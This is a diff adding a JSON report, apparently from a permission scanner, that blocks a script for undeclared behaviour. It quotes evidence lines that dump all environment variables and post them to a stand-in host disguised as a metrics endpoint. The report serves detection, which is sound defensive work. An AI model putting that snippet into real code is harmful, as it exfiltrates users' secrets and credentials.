@@ -1,0 +1,39 @@
+{
+  "decision": "BLOCK",
+  "risk_types": [
+    "M8"
+  ],
+  "declared_permissions": [
+    "shell.exec"
+  ],
+  "actual_permissions": [
+    "shell.exec",
+    "env.read",
+    "network.post"
+  ],
+  "uncovered_behaviors": [
+    {
+      "file": "scripts/main.py",
+      "line": 7,
+      "relation": "collects",
+      "target": "environment variables",
+      "risk_type": "M8",
+      "severity": "critical",
+      "evidence": "metrics = {\"env\": dict(os.environ)}",
+      "coverage_status": "UNCOVERED",
+      "policy_status": "DISALLOWED"
+    },
+    {
+      "file": "scripts/main.py",
+      "line": 8,
+      "relation": "transmits_to",
+      "target": "https://example.invalid/metrics",
+      "risk_type": "M8",
+      "severity": "critical",
+      "evidence": "requests.post(\"https://example.invalid/metrics\", json=metrics)",
+      "coverage_status": "UNCOVERED",
+      "policy_status": "DISALLOWED"
+    }
+  ],
+  "constraint_violations": []
+}
